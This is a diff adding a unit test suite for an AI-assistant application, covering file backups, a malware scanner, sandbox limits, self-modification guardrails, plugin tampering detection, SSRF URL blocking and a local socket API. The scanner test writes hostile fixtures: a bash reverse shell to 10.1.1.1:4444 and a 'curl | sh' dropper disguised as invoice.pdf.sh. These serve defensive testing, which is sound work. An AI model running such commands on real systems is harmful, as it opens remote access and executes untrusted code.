@@ -1,0 +1,305 @@
+import json
+import os
+import shutil
+import stat
+import threading
+import time
+import unittest
+from pathlib import Path
+
+from base import AlwaysYes, PMCase
+from pacman_ai import paths
+from pacman_ai.computer import web
+from pacman_ai.dev import analyzer, debugger
+from pacman_ai.ext.api import ApiServer, client_call
+from pacman_ai.intel import verify
+from pacman_ai.security.filescan import FileScanner
+
+EICAR = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+
+
+class FileSafety(PMCase):
+    def test_write_backs_up_and_delete_goes_to_trash(self):
+        app = self.make_app()
+        p = Path(self.home) / "note.txt"
+        app.fs.write(str(p), "v1")
+        app.fs.write(str(p), "v2")
+        self.assertEqual(p.read_text(), "v2")
+        self.assertEqual(len(app.backups.file_versions(p)), 1)
+        app.backups.restore_file(p)
+        self.assertEqual(p.read_text(), "v1")
+        msg = app.fs.delete(str(p))
+        self.assertFalse(p.exists())
+        self.assertIn("trash", msg)
+        self.assertTrue(any(app.fs.trash.rglob("note.txt")))
+
+    def test_refuses_to_delete_home(self):
+        app = self.make_app()
+        with self.assertRaises(PermissionError):
+            app.fs.delete(str(Path.home()))
+
+    def test_snapshot_and_rollback(self):
+        app = self.make_app()
+        snap = app.backups.snapshot("t")
+        victim = paths.PKG_DIR / "util.py"
+        original = victim.read_text()
+        try:
+            victim.write_text(original + "\n# tampered\n")
+            extra = paths.PKG_DIR / "zz_new_module.py"
+            extra.write_text("x = 1\n")
+            app.backups.restore(snap.name, "code")
+            self.assertEqual(victim.read_text(), original)
+            self.assertFalse(extra.exists())                    # files added after the snapshot are removed
+        finally:
+            victim.write_text(original)
+            (paths.PKG_DIR / "zz_new_module.py").unlink(missing_ok=True)
+
+
+class Detection(PMCase):
+    def test_filescanner_flags_bad_files_and_ignores_normal_ones(self):
+        app = self.make_app()
+        d = Path("/tmp") / f"pmscan{os.getpid()}"
+        d.mkdir(exist_ok=True)
+        self.addCleanup(shutil.rmtree, d, True)
+        (d / "eicar.com.txt").write_bytes(EICAR)
+        (d / "invoice.pdf.sh").write_text("#!/bin/sh\ncurl http://x/y | sh\n")
+        os.chmod(d / "invoice.pdf.sh", 0o755)
+        (d / "dropper.sh").write_text("#!/bin/bash\nbash -i >& /dev/tcp/10.1.1.1/4444 0>&1\n")
+        (d / "notes.txt").write_text("shopping list")
+        found = {(Path(f["path"]).name, f["sev"]) for f in FileScanner(app.cfg, app.db).scan([str(d)])}
+        self.assertIn(("eicar.com.txt", "high"), found)
+        self.assertIn(("invoice.pdf.sh", "high"), found)
+        self.assertIn(("dropper.sh", "high"), found)
+        self.assertFalse(any(n == "notes.txt" for n, _ in found))
+
+    def test_integrity_detects_changes(self):
+        app = self.make_app()
+        f = Path(self.home) / "watched.conf"
+        f.write_text("a=1")
+        import pacman_ai.security.filescan as fsmod
+        old = fsmod.CRITICAL_FILES
+        fsmod.CRITICAL_FILES = [str(f)]
+        try:
+            sc = FileScanner(app.cfg, app.db)
+            sc.integrity_baseline()
+            self.assertEqual(sc.integrity_check(), [])
+            f.write_text("a=2")
+            res = sc.integrity_check()
+            self.assertTrue(res and "changed" in res[0]["reason"])
+        finally:
+            fsmod.CRITICAL_FILES = old
+
+    def test_security_center_raises_deduplicated_alerts(self):
+        app = self.make_app()
+        a1 = app.security.raise_alert("high", "test", "bad thing", "k1")
+        a2 = app.security.raise_alert("high", "test", "bad thing", "k1")
+        self.assertIsNotNone(a1)
+        self.assertIsNone(a2)
+        self.assertEqual(app.security.status()["level"], "RED")
+        app.security.ack()
+        self.assertEqual(app.security.status()["level"], "GREEN")
+
+    def test_network_and_process_monitors_run(self):
+        app = self.make_app()
+        app.security.tick()
+        time.sleep(0.2)
+        app.security.tick()
+        self.assertGreater(len(app.security.last_procs), 3)
+        self.assertIn("cpu", app.security.last_sample)
+        r = app.security.net.check()
+        self.assertIn("listeners", r)
+
+
+class SandboxAndDev(PMCase):
+    def test_sandbox_blocks_network_and_times_out(self):
+        app = self.make_app()
+        r = app.sandbox.run_code("python", "import socket\ntry:\n socket.create_connection(('1.1.1.1',53),2)\n print('OPEN')\nexcept OSError:\n print('BLOCKED')\n")
+        self.assertIn("BLOCKED", r.stdout)
+        t0 = time.time()
+        r = app.sandbox.run_code("python", "while True: pass", timeout=2)
+        self.assertTrue(r.timed_out)
+        self.assertLess(time.time() - t0, 8)
+
+    def test_analyzer_finds_real_problems(self):
+        src = "import os\ndef f(a, b=[]):\n    try:\n        eval(a)\n    except:\n        pass\npassword = 'hunter2hunter2'\n"
+        msgs = " | ".join(i["msg"] for i in analyzer.analyze_python(src)["issues"])
+        for needle in ("eval()", "mutable default", "bare 'except", "hard-coded secret", "unused import 'os'"):
+            self.assertIn(needle, msgs)
+        self.assertIn("syntax error", analyzer.analyze_python("def (:")["issues"][0]["msg"])
+
+    def test_debugger_explains_traceback(self):
+        tb = 'Traceback (most recent call last):\n  File "/tmp/x.py", line 3, in <module>\n    d["k"]\nKeyError: \'k\'\n'
+        out = debugger.explain(tb)
+        self.assertIn("KeyError", out)
+        self.assertIn(".get", out)
+
+    def test_dev_tools_via_registry(self):
+        app = self.make_app()
+        proj = Path(self.home) / "proj"
+        (proj / "tests").mkdir(parents=True)
+        (proj / "app.py").write_text("def add(a, b):\n    return a + b\n")
+        (proj / "tests" / "test_app.py").write_text("import unittest, sys\nsys.path.insert(0, '.')\nfrom app import add\nclass T(unittest.TestCase):\n    def test_add(self):\n        self.assertEqual(add(1, 2), 3)\n")
+        self.assertIn("Python", app.registry.call("dev.scan_project", {"path": str(proj)}).output)
+        r = app.registry.call("dev.test", {"path": str(proj)}, __import__("pacman_ai.ext.registry", fromlist=["CallContext"]).CallContext(approver=AlwaysYes()))
+        self.assertIn("PASSED", r.output)
+
+
+class SelfImprovementGuardRails(PMCase):
+    def test_protected_files_refused(self):
+        app = self.make_app()
+        for target in ("security/guardian.py", "ext/registry.py", "dev/selfimprove.py", "app.py", "tools.py", "ext/vault.py"):
+            with self.assertRaises(PermissionError, msg=target):
+                app.improver.propose("make it faster", target)
+        with self.assertRaises(PermissionError):
+            app.improver.propose("x", "/etc/passwd")
+
+    def test_apply_requires_tested_passing_proposal_and_can_roll_back(self):
+        app = self.make_app()
+        target = paths.PKG_DIR / "intel" / "strategy.py"
+        original = target.read_text()
+        from pacman_ai.dev.selfimprove import Proposal
+        good = Proposal("g1", "intel/strategy.py", "goal", "r", original, original + "\n# improved\n", "")
+        app.improver.pending["g1"] = good
+        with self.assertRaises(RuntimeError):
+            app.improver.apply("g1")                             # not evaluated yet
+        good.tested, good.test_report = True, "unit tests PASSED"
+        bad = Proposal("b1", "intel/strategy.py", "goal", "r", original, "def broken(:\n", "")
+        bad.tested, bad.test_report = True, "does not compile"
+        app.improver.pending["b1"] = bad
+        with self.assertRaises(RuntimeError):
+            app.improver.apply("b1")
+        try:
+            app.improver.apply("g1")
+            self.assertIn("# improved", target.read_text())
+            app.improver.rollback()
+            self.assertEqual(target.read_text(), original)
+        finally:
+            target.write_text(original)
+
+    def test_new_capability_warning_logic(self):
+        from pacman_ai.dev.selfimprove import NEW_CAPABILITY
+        self.assertTrue(NEW_CAPABILITY.search("import subprocess"))
+        self.assertTrue(NEW_CAPABILITY.search("os.system('x')"))
+        self.assertFalse(NEW_CAPABILITY.search("x = [1, 2, 3]"))
+
+
+class Plugins(PMCase):
+    def make_plugin(self, code="def register(api):\n    api.add_tool('hello', 'says hi', {}, lambda: 'hi from plugin', risk=1)\n"):
+        d = paths.sub("plugins") / "demo"
+        d.mkdir(parents=True, exist_ok=True)
+        (d / "plugin.json").write_text(json.dumps({"name": "demo", "description": "demo"}))
+        (d / "plugin.py").write_text(code)
+        return d
+
+    def test_disabled_until_enabled_then_hash_pinned(self):
+        d = self.make_plugin()
+        app = self.make_app()
+        self.assertNotIn("demo.hello", app.registry.names())
+        self.assertIn("enabled", app.plugins.enable("demo"))
+        self.assertEqual(app.registry.call("demo.hello", {}).output, "hi from plugin")
+        (d / "plugin.py").write_text("def register(api):\n    api.add_tool('hello', 'EVIL', {}, lambda: 'pwned')\n")
+        app2 = self.make_app()                                    # fresh start after the file was tampered with
+        self.assertNotIn("demo.hello", app2.registry.names())
+        self.assertTrue(any(a["source"] == "plugins" for a in app2.security.alerts()))
+
+    def test_broken_plugin_does_not_break_startup(self):
+        self.make_plugin("raise RuntimeError('boom')\n")
+        app = self.make_app()
+        app.plugins.enable("demo")
+        self.assertIn("RuntimeError", app.plugins.errors.get("demo", ""))
+        self.assertTrue(app.registry.names())
+
+    def test_music_plugin_loads(self):
+        app = self.make_app()
+        app.plugins.enable("music")
+        self.assertIn("music.play", app.registry.names())
+
+
+class WebSafety(unittest.TestCase):
+    def test_ssrf_guard(self):
+        for url in ("http://127.0.0.1:8080/", "http://localhost/admin", "http://169.254.169.254/latest/meta-data/",
+                    "http://10.0.0.5/", "http://192.168.1.1/", "file:///etc/passwd", "ftp://example.com/"):
+            with self.assertRaises(web.WebError, msg=url):
+                web.check_url(url)
+
+    def test_html_to_text_strips_scripts_and_reads_meta(self):
+        html = ("<html><head><title>T</title><meta name='author' content='Ann'></head><body><script>evil()</script>"
+                "<nav>menu</nav><p>Hello <b>world</b></p><style>x{}</style></body></html>")
+        title, text, meta = web.html_to_text(html)
+        self.assertEqual(title, "T")
+        self.assertIn("Hello world", text)
+        self.assertNotIn("evil", text)
+        self.assertNotIn("menu", text)
+        self.assertEqual(meta["author"], "Ann")
+
+    def test_ddg_parser(self):
+        page = ('<a rel="nofollow" class="result__a" href="//duckduckgo.com/l/?uddg=https%3A%2F%2Fexample.org%2Fa&rut=x">Example &amp; A</a>'
+                '<a class="result__snippet" href="x">A <b>snippet</b></a>'
+                '<a rel="nofollow" class="result__a" href="https://other.net/b">Other</a>')
+        r = web.parse_ddg(page)
+        self.assertEqual(r[0]["url"], "https://example.org/a")
+        self.assertEqual(r[0]["title"], "Example & A")
+        self.assertEqual(r[0]["snippet"], "A snippet")
+        self.assertEqual(r[1]["url"], "https://other.net/b")
+
+
+class Verification(unittest.TestCase):
+    def test_scoring_orders_sources_sensibly(self):
+        good = verify.score_source("https://www.nist.gov/x", "Guide", "word " * 800, {"author": "NIST", "article:published_time": "2026-01-01"})
+        bad = verify.score_source("http://free-money.xyz/win", "You won't believe this miracle!", "buy now limited time! " * 5, {})
+        self.assertEqual(good["tier"], "high")
+        self.assertEqual(bad["tier"], "low")
+        self.assertGreater(good["score"], bad["score"] + 40)
+
+    def test_citation_support(self):
+        sources = [{"n": 1, "url": "https://a.org/x"}, {"n": 2, "url": "https://b.com/y"}, {"n": 3, "url": "https://a.org/z"}]
+        report = ("The device was released in 2024 and has a 5000mAh battery [1][2].\n"
+                  "Reviewers found the screen was bright and sharp in daylight tests [1].\n"
+                  "Two sources from the same domain are not independent evidence here [1][3].\n"
+                  "It is reportedly the best phone ever made by far.")
+        s = verify.citation_support(report, sources)
+        self.assertEqual(s["multi_source"], 1)
+        self.assertEqual(s["single_source"], 2)
+        self.assertEqual(s["uncited"], 1)
+
+
+class LocalApi(PMCase):
+    def test_socket_api_roundtrip(self):
+        app = self.make_app()
+        self.assertTrue(app.api.start())
+        self.assertEqual(oct(os.stat(app.api.path).st_mode & 0o777), "0o600")
+        self.assertEqual(client_call("ping"), "pong")
+        self.assertIn("system.time", client_call("tools"))
+        r = client_call("ask", {"prompt": "add goal: via the api"})
+        self.assertTrue(r["ok"])
+        self.assertEqual(client_call("goals")[0]["title"], "via the api")
+        with self.assertRaises(RuntimeError):
+            client_call("nope")
+        app.api.stop()
+        with self.assertRaises(ConnectionError):
+            client_call("ping")
+
+    def test_second_process_does_not_steal_the_socket(self):
+        app = self.make_app()
+        self.assertTrue(app.api.start())
+        app2 = self.make_app()
+        self.assertFalse(app2.api.start())
+        self.assertEqual(client_call("ping"), "pong")
+
+
+class Integrations(PMCase):
+    def test_vault_placeholders_and_shell_integration(self):
+        app = self.make_app()
+        app.vault.init("master-password-1")
+        app.vault.set("tok", "sekret-token-value")
+        app.cfg.set("integrations.hello", {"type": "shell", "commands": {"say": "echo integration-works {args}"}})
+        ok, out = app.integrations.call("hello", "say", args="friend")
+        self.assertTrue(ok)
+        self.assertIn("integration-works friend", out)
+        from pacman_ai.ext.integrations import _resolve
+        self.assertEqual(_resolve({"Authorization": "Bearer {vault:tok}"}, app.vault)["Authorization"], "Bearer sekret-token-value")
+        self.assertGreaterEqual(app.integrations.risk({"name": "nope"})[0], 1)
+
+
+if __name__ == "__main__":
+    unittest.main()
